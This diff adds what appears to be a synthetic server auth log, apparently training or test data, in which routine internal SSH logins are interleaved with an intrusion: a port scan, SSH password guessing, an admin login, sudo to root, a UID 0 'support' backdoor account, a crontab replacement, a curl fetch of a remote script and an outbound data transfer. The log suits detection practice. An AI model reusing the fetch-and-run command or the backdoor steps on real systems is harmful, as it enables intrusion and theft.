@@ -1,0 +1,166 @@
+Sep 21 08:00:00 web-prod-01 sshd[2737]: Accepted password for bob from 10.0.1.29 port 49958 ssh2
+Sep 21 08:01:00 web-prod-01 sshd[3274]: Accepted password for alice from 10.0.1.47 port 43582 ssh2
+Sep 21 08:04:00 web-prod-01 sshd[5690]: Accepted password for emma from 10.0.1.56 port 51800 ssh2
+Sep 21 08:07:00 web-prod-01 sshd[6663]: Accepted password for alice from 10.0.1.59 port 52929 ssh2
+Sep 21 08:09:00 web-prod-01 sshd[9988]: Accepted password for carol from 10.0.1.41 port 43038 ssh2
+Sep 21 08:10:00 web-prod-01 sshd[2877]: Accepted password for carol from 10.0.1.30 port 47327 ssh2
+Sep 21 08:12:00 web-prod-01 sshd[6789]: Accepted password for bob from 10.0.1.37 port 40726 ssh2
+Sep 21 08:15:00 web-prod-01 sshd[5553]: Accepted password for emma from 10.0.1.37 port 53771 ssh2
+Sep 21 08:19:00 web-prod-01 sshd[4745]: Accepted password for carol from 10.0.1.43 port 55760 ssh2
+Sep 21 08:23:00 web-prod-01 sshd[7651]: Accepted password for bob from 10.0.1.43 port 53742 ssh2
+Sep 21 08:27:00 web-prod-01 sshd[7387]: Accepted password for alice from 10.0.1.38 port 45138 ssh2
+Sep 21 08:30:00 web-prod-01 sshd[9637]: Accepted password for bob from 10.0.1.58 port 43430 ssh2
+Sep 21 08:31:00 web-prod-01 sshd[1245]: Accepted password for alice from 10.0.1.54 port 49698 ssh2
+Sep 21 08:34:00 web-prod-01 sshd[8428]: Accepted password for carol from 10.0.1.53 port 46981 ssh2
+Sep 21 08:37:00 web-prod-01 sshd[4258]: Accepted password for david from 10.0.1.38 port 49612 ssh2
+Sep 21 08:40:00 web-prod-01 sshd[9909]: Accepted password for carol from 10.0.1.31 port 54631 ssh2
+Sep 21 08:42:00 web-prod-01 sshd[6634]: Accepted password for bob from 10.0.1.41 port 50589 ssh2
+Sep 21 08:43:00 web-prod-01 sshd[4357]: Accepted password for emma from 10.0.1.20 port 52403 ssh2
+Sep 21 08:46:00 web-prod-01 sshd[8274]: Accepted password for bob from 10.0.1.23 port 47076 ssh2
+Sep 21 08:50:00 web-prod-01 sshd[6682]: Accepted password for emma from 10.0.1.50 port 55441 ssh2
+Sep 21 08:52:00 web-prod-01 sshd[4148]: Accepted password for david from 10.0.1.22 port 40077 ssh2
+Sep 21 08:55:00 web-prod-01 sshd[5574]: Accepted password for bob from 10.0.1.23 port 49374 ssh2
+Sep 21 08:56:00 web-prod-01 sshd[5609]: Accepted password for bob from 10.0.1.32 port 43290 ssh2
+Sep 21 08:57:00 web-prod-01 sshd[5156]: Accepted password for alice from 10.0.1.33 port 52705 ssh2
+Sep 21 08:58:00 web-prod-01 sshd[2231]: Accepted password for alice from 10.0.1.48 port 57073 ssh2
+Sep 21 09:01:00 web-prod-01 sshd[4405]: Accepted password for alice from 10.0.1.57 port 41768 ssh2
+Sep 21 09:04:00 web-prod-01 sshd[6319]: Accepted password for emma from 10.0.1.27 port 44251 ssh2
+Sep 21 09:08:00 web-prod-01 sshd[5576]: Accepted password for david from 10.0.1.46 port 56384 ssh2
+Sep 21 09:12:00 web-prod-01 sshd[8892]: Accepted password for david from 10.0.1.26 port 40606 ssh2
+Sep 21 09:12:00 web-prod-01 kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.148.10.77 DST=10.0.1.10 PROTO=TCP SPT=59943 DPT=21 SYN
+Sep 21 09:12:06 web-prod-01 kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.148.10.77 DST=10.0.1.10 PROTO=TCP SPT=54093 DPT=22 SYN
+Sep 21 09:12:13 web-prod-01 kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.148.10.77 DST=10.0.1.10 PROTO=TCP SPT=50889 DPT=23 SYN
+Sep 21 09:12:18 web-prod-01 kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.148.10.77 DST=10.0.1.10 PROTO=TCP SPT=56692 DPT=25 SYN
+Sep 21 09:12:21 web-prod-01 kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.148.10.77 DST=10.0.1.10 PROTO=TCP SPT=49175 DPT=80 SYN
+Sep 21 09:12:29 web-prod-01 kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.148.10.77 DST=10.0.1.10 PROTO=TCP SPT=57380 DPT=443 SYN
+Sep 21 09:12:36 web-prod-01 kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.148.10.77 DST=10.0.1.10 PROTO=TCP SPT=45953 DPT=3306 SYN
+Sep 21 09:12:39 web-prod-01 kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.148.10.77 DST=10.0.1.10 PROTO=TCP SPT=42086 DPT=3389 SYN
+Sep 21 09:12:44 web-prod-01 kernel: [UFW BLOCK] IN=eth0 OUT= SRC=45.148.10.77 DST=10.0.1.10 PROTO=TCP SPT=51490 DPT=8080 SYN
+Sep 21 09:15:00 web-prod-01 sshd[7495]: Accepted password for alice from 10.0.1.34 port 46844 ssh2
+Sep 21 09:19:00 web-prod-01 sshd[9292]: Accepted password for carol from 10.0.1.29 port 52235 ssh2
+Sep 21 09:20:00 web-prod-01 sshd[1734]: Accepted password for david from 10.0.1.25 port 58495 ssh2
+Sep 21 09:23:00 web-prod-01 sshd[9653]: Accepted password for bob from 10.0.1.51 port 41600 ssh2
+Sep 21 09:25:00 web-prod-01 sshd[7517]: Failed password for oracle from 45.148.10.77 port 40520 ssh2
+Sep 21 09:25:03 web-prod-01 sshd[5046]: Failed password for ubuntu from 45.148.10.77 port 45679 ssh2
+Sep 21 09:25:04 web-prod-01 sshd[2159]: Failed password for admin from 45.148.10.77 port 46073 ssh2
+Sep 21 09:25:06 web-prod-01 sshd[2366]: Failed password for test from 45.148.10.77 port 50118 ssh2
+Sep 21 09:25:07 web-prod-01 sshd[2414]: Failed password for root from 45.148.10.77 port 40490 ssh2
+Sep 21 09:25:12 web-prod-01 sshd[5619]: Failed password for alice from 45.148.10.77 port 52872 ssh2
+Sep 21 09:25:16 web-prod-01 sshd[1897]: Failed password for test from 45.148.10.77 port 59947 ssh2
+Sep 21 09:25:19 web-prod-01 sshd[6977]: Failed password for admin from 45.148.10.77 port 52662 ssh2
+Sep 21 09:25:23 web-prod-01 sshd[3756]: Failed password for test from 45.148.10.77 port 42103 ssh2
+Sep 21 09:25:25 web-prod-01 sshd[5155]: Failed password for test from 45.148.10.77 port 42080 ssh2
+Sep 21 09:25:27 web-prod-01 sshd[9341]: Failed password for root from 45.148.10.77 port 43928 ssh2
+Sep 21 09:25:32 web-prod-01 sshd[4631]: Failed password for ubuntu from 45.148.10.77 port 58555 ssh2
+Sep 21 09:25:37 web-prod-01 sshd[7615]: Failed password for user from 45.148.10.77 port 50529 ssh2
+Sep 21 09:25:41 web-prod-01 sshd[5801]: Failed password for user from 45.148.10.77 port 46511 ssh2
+Sep 21 09:25:44 web-prod-01 sshd[1192]: Failed password for root from 45.148.10.77 port 42087 ssh2
+Sep 21 09:25:45 web-prod-01 sshd[9617]: Failed password for ubuntu from 45.148.10.77 port 47520 ssh2
+Sep 21 09:25:49 web-prod-01 sshd[9130]: Failed password for user from 45.148.10.77 port 51869 ssh2
+Sep 21 09:25:52 web-prod-01 sshd[2802]: Failed password for user from 45.148.10.77 port 48662 ssh2
+Sep 21 09:25:54 web-prod-01 sshd[1984]: Failed password for alice from 45.148.10.77 port 42459 ssh2
+Sep 21 09:25:55 web-prod-01 sshd[9114]: Failed password for ubuntu from 45.148.10.77 port 54143 ssh2
+Sep 21 09:25:59 web-prod-01 sshd[1912]: Failed password for alice from 45.148.10.77 port 50633 ssh2
+Sep 21 09:26:02 web-prod-01 sshd[4937]: Failed password for postgres from 45.148.10.77 port 58293 ssh2
+Sep 21 09:26:03 web-prod-01 sshd[9622]: Failed password for user from 45.148.10.77 port 41715 ssh2
+Sep 21 09:26:08 web-prod-01 sshd[3731]: Failed password for user from 45.148.10.77 port 48056 ssh2
+Sep 21 09:26:12 web-prod-01 sshd[7948]: Failed password for postgres from 45.148.10.77 port 58333 ssh2
+Sep 21 09:26:14 web-prod-01 sshd[5154]: Failed password for ubuntu from 45.148.10.77 port 44136 ssh2
+Sep 21 09:26:19 web-prod-01 sshd[3298]: Failed password for ubuntu from 45.148.10.77 port 54533 ssh2
+Sep 21 09:26:22 web-prod-01 sshd[4058]: Failed password for alice from 45.148.10.77 port 51130 ssh2
+Sep 21 09:26:23 web-prod-01 sshd[6958]: Failed password for oracle from 45.148.10.77 port 54981 ssh2
+Sep 21 09:26:25 web-prod-01 sshd[3778]: Failed password for test from 45.148.10.77 port 51356 ssh2
+Sep 21 09:26:30 web-prod-01 sshd[4992]: Failed password for oracle from 45.148.10.77 port 51369 ssh2
+Sep 21 09:26:33 web-prod-01 sshd[9978]: Failed password for postgres from 45.148.10.77 port 58295 ssh2
+Sep 21 09:26:37 web-prod-01 sshd[6075]: Failed password for root from 45.148.10.77 port 56322 ssh2
+Sep 21 09:26:41 web-prod-01 sshd[8637]: Failed password for ubuntu from 45.148.10.77 port 53293 ssh2
+Sep 21 09:26:42 web-prod-01 sshd[4520]: Failed password for test from 45.148.10.77 port 56981 ssh2
+Sep 21 09:26:45 web-prod-01 sshd[1433]: Failed password for alice from 45.148.10.77 port 49918 ssh2
+Sep 21 09:26:50 web-prod-01 sshd[2634]: Failed password for user from 45.148.10.77 port 59584 ssh2
+Sep 21 09:26:53 web-prod-01 sshd[8593]: Failed password for postgres from 45.148.10.77 port 40376 ssh2
+Sep 21 09:26:58 web-prod-01 sshd[2542]: Failed password for alice from 45.148.10.77 port 41019 ssh2
+Sep 21 09:27:00 web-prod-01 sshd[5565]: Accepted password for carol from 10.0.1.53 port 47694 ssh2
+Sep 21 09:27:02 web-prod-01 sshd[6401]: Failed password for oracle from 45.148.10.77 port 49272 ssh2
+Sep 21 09:27:06 web-prod-01 sshd[8760]: Failed password for admin from 45.148.10.77 port 51202 ssh2
+Sep 21 09:27:08 web-prod-01 sshd[8885]: Failed password for root from 45.148.10.77 port 51253 ssh2
+Sep 21 09:27:13 web-prod-01 sshd[3130]: Failed password for alice from 45.148.10.77 port 57658 ssh2
+Sep 21 09:27:16 web-prod-01 sshd[7930]: Failed password for user from 45.148.10.77 port 45144 ssh2
+Sep 21 09:27:19 web-prod-01 sshd[1931]: Failed password for ubuntu from 45.148.10.77 port 42947 ssh2
+Sep 21 09:27:21 web-prod-01 sshd[9861]: Failed password for test from 45.148.10.77 port 44596 ssh2
+Sep 21 09:27:26 web-prod-01 sshd[8806]: Failed password for ubuntu from 45.148.10.77 port 52154 ssh2
+Sep 21 09:27:27 web-prod-01 sshd[3571]: Failed password for ubuntu from 45.148.10.77 port 43190 ssh2
+Sep 21 09:28:00 web-prod-01 sshd[4646]: Accepted password for carol from 10.0.1.43 port 56563 ssh2
+Sep 21 09:31:00 web-prod-01 sshd[8199]: Accepted password for carol from 10.0.1.53 port 45949 ssh2
+Sep 21 09:31:00 web-prod-01 sshd[5521]: Accepted password for admin from 45.148.10.77 port 52344 ssh2
+Sep 21 09:31:03 web-prod-01 sshd[5521]: pam_unix(sshd:session): session opened for user admin by (uid=0)
+Sep 21 09:31:35 web-prod-01 sudo:    admin : TTY=pts/0 ; PWD=/home/admin ; USER=root ; COMMAND=/bin/bash
+Sep 21 09:32:03 web-prod-01 useradd[6012]: new user: name=support, UID=0, GID=0, home=/home/support, shell=/bin/bash
+Sep 21 09:32:08 web-prod-01 passwd[6015]: password changed for support
+Sep 21 09:32:33 web-prod-01 crontab[6120]: (root) REPLACE (root)
+Sep 21 09:32:41 web-prod-01 systemd[1]: Started curl http://45.148.10.77/x.sh via /tmp/.update.sh
+Sep 21 09:33:00 web-prod-01 sshd[6700]: Accepted password for emma from 10.0.1.29 port 43896 ssh2
+Sep 21 09:36:00 web-prod-01 sshd[5553]: Accepted password for alice from 10.0.1.59 port 42947 ssh2
+Sep 21 09:36:41 web-prod-01 kernel: [UFW ALLOW] IN= OUT=eth0 SRC=10.0.1.10 DST=45.148.10.77 PROTO=TCP SPT=44122 DPT=443 LEN=1048576
+Sep 21 09:37:11 web-prod-01 sshd[5521]: pam_unix(sshd:session): session closed for user admin
+Sep 21 09:40:00 web-prod-01 sshd[4156]: Accepted password for bob from 10.0.1.48 port 43229 ssh2
+Sep 21 09:41:00 web-prod-01 sshd[6080]: Accepted password for bob from 10.0.1.47 port 58607 ssh2
+Sep 21 09:43:00 web-prod-01 sshd[4732]: Accepted password for david from 10.0.1.43 port 46553 ssh2
+Sep 21 09:44:00 web-prod-01 sshd[5780]: Accepted password for emma from 10.0.1.50 port 42521 ssh2
+Sep 21 09:46:00 web-prod-01 sshd[6171]: Accepted password for david from 10.0.1.39 port 58115 ssh2
+Sep 21 09:48:00 web-prod-01 sshd[2754]: Accepted password for carol from 10.0.1.51 port 57080 ssh2
+Sep 21 09:51:00 web-prod-01 sshd[3929]: Accepted password for david from 10.0.1.20 port 48984 ssh2
+Sep 21 09:54:00 web-prod-01 sshd[2907]: Accepted password for carol from 10.0.1.55 port 40036 ssh2
+Sep 21 09:58:00 web-prod-01 sshd[9637]: Accepted password for carol from 10.0.1.26 port 46053 ssh2
+Sep 21 10:00:00 web-prod-01 sshd[6095]: Accepted password for emma from 10.0.1.53 port 58618 ssh2
+Sep 21 10:01:00 web-prod-01 sshd[3776]: Accepted password for alice from 10.0.1.49 port 54688 ssh2
+Sep 21 10:03:00 web-prod-01 sshd[5885]: Accepted password for alice from 10.0.1.42 port 47833 ssh2
+Sep 21 10:04:00 web-prod-01 sshd[9016]: Accepted password for bob from 10.0.1.56 port 57987 ssh2
+Sep 21 10:05:00 web-prod-01 sshd[7500]: Accepted password for emma from 10.0.1.56 port 42826 ssh2
+Sep 21 10:06:00 web-prod-01 sshd[9705]: Accepted password for david from 10.0.1.41 port 45306 ssh2
+Sep 21 10:06:00 web-prod-01 sshd[1353]: Accepted password for emma from 10.0.1.22 port 50832 ssh2
+Sep 21 10:07:00 web-prod-01 sshd[7343]: Accepted password for alice from 10.0.1.53 port 49581 ssh2
+Sep 21 10:09:00 web-prod-01 sshd[6605]: Accepted password for emma from 10.0.1.48 port 47262 ssh2
+Sep 21 10:10:00 web-prod-01 sshd[1101]: Accepted password for emma from 10.0.1.37 port 45525 ssh2
+Sep 21 10:11:00 web-prod-01 sshd[7506]: Accepted password for david from 10.0.1.21 port 51516 ssh2
+Sep 21 10:11:00 web-prod-01 sshd[5356]: Accepted password for david from 10.0.1.48 port 51478 ssh2
+Sep 21 10:13:00 web-prod-01 sshd[8461]: Accepted password for bob from 10.0.1.24 port 59096 ssh2
+Sep 21 10:13:00 web-prod-01 sshd[2371]: Accepted password for emma from 10.0.1.37 port 48976 ssh2
+Sep 21 10:14:00 web-prod-01 sshd[6888]: Accepted password for emma from 10.0.1.32 port 58382 ssh2
+Sep 21 10:15:00 web-prod-01 sshd[7587]: Accepted password for david from 10.0.1.46 port 57153 ssh2
+Sep 21 10:17:00 web-prod-01 sshd[3629]: Accepted password for carol from 10.0.1.52 port 57662 ssh2
+Sep 21 10:18:00 web-prod-01 sshd[8088]: Accepted password for bob from 10.0.1.58 port 52463 ssh2
+Sep 21 10:19:00 web-prod-01 sshd[3861]: Accepted password for alice from 10.0.1.55 port 50989 ssh2
+Sep 21 10:20:00 web-prod-01 sshd[7474]: Accepted password for bob from 10.0.1.38 port 51927 ssh2
+Sep 21 10:20:00 web-prod-01 sshd[6524]: Accepted password for bob from 10.0.1.55 port 41067 ssh2
+Sep 21 10:22:00 web-prod-01 sshd[1111]: Accepted password for david from 10.0.1.38 port 44913 ssh2
+Sep 21 10:23:00 web-prod-01 sshd[8267]: Accepted password for david from 10.0.1.32 port 40255 ssh2
+Sep 21 10:24:00 web-prod-01 sshd[3310]: Accepted password for alice from 10.0.1.40 port 53487 ssh2
+Sep 21 10:24:00 web-prod-01 sshd[4016]: Accepted password for carol from 10.0.1.53 port 43723 ssh2
+Sep 21 10:26:00 web-prod-01 sshd[1623]: Accepted password for emma from 10.0.1.59 port 59637 ssh2
+Sep 21 10:27:00 web-prod-01 sshd[3420]: Accepted password for carol from 10.0.1.35 port 54157 ssh2
+Sep 21 10:30:00 web-prod-01 sshd[8691]: Accepted password for carol from 10.0.1.35 port 44237 ssh2
+Sep 21 10:30:00 web-prod-01 sshd[1268]: Accepted password for emma from 10.0.1.53 port 49697 ssh2
+Sep 21 10:31:00 web-prod-01 sshd[2461]: Accepted password for carol from 10.0.1.23 port 50525 ssh2
+Sep 21 10:34:00 web-prod-01 sshd[5686]: Accepted password for carol from 10.0.1.31 port 45085 ssh2
+Sep 21 10:35:00 web-prod-01 sshd[3262]: Accepted password for alice from 10.0.1.47 port 47644 ssh2
+Sep 21 10:37:00 web-prod-01 sshd[9112]: Accepted password for carol from 10.0.1.46 port 51878 ssh2
+Sep 21 10:40:00 web-prod-01 sshd[8865]: Accepted password for carol from 10.0.1.56 port 59524 ssh2
+Sep 21 10:43:00 web-prod-01 sshd[8294]: Accepted password for bob from 10.0.1.47 port 53946 ssh2
+Sep 21 10:44:00 web-prod-01 sshd[1607]: Accepted password for emma from 10.0.1.29 port 55594 ssh2
+Sep 21 10:45:00 web-prod-01 sshd[9611]: Accepted password for carol from 10.0.1.55 port 41294 ssh2
+Sep 21 10:48:00 web-prod-01 sshd[9996]: Accepted password for carol from 10.0.1.40 port 59487 ssh2
+Sep 21 10:50:00 web-prod-01 sshd[9831]: Accepted password for emma from 10.0.1.27 port 44866 ssh2
+Sep 21 10:52:00 web-prod-01 sshd[4474]: Accepted password for david from 10.0.1.37 port 51747 ssh2
+Sep 21 10:54:00 web-prod-01 sshd[8030]: Accepted password for emma from 10.0.1.25 port 54667 ssh2
+Sep 21 10:55:00 web-prod-01 sshd[2483]: Accepted password for emma from 10.0.1.47 port 40225 ssh2
+Sep 21 10:57:00 web-prod-01 sshd[6288]: Accepted password for bob from 10.0.1.31 port 47562 ssh2
+Sep 21 11:00:00 web-prod-01 sshd[8153]: Accepted password for david from 10.0.1.57 port 57232 ssh2
+Sep 21 11:01:00 web-prod-01 sshd[6923]: Accepted password for alice from 10.0.1.50 port 54546 ssh2
+Sep 21 11:02:00 web-prod-01 sshd[8567]: Accepted password for emma from 10.0.1.22 port 41487 ssh2
+Sep 21 11:04:00 web-prod-01 sshd[7357]: Accepted password for bob from 10.0.1.55 port 46755 ssh2
+Sep 21 11:06:00 web-prod-01 sshd[6605]: Accepted password for alice from 10.0.1.59 port 40804 ssh2
+Sep 21 11:07:00 web-prod-01 sshd[6092]: Accepted password for bob from 10.0.1.57 port 43271 ssh2
+Sep 21 11:08:00 web-prod-01 sshd[1081]: Accepted password for carol from 10.0.1.25 port 42678 ssh2
+Sep 21 11:11:00 web-prod-01 sshd[1069]: Accepted password for bob from 10.0.1.30 port 59531 ssh2
+Sep 21 11:14:00 web-prod-01 sshd[8183]: Accepted password for alice from 10.0.1.33 port 51694 ssh2
+Sep 21 11:17:00 web-prod-01 sshd[4794]: Accepted password for bob from 10.0.1.46 port 56819 ssh2
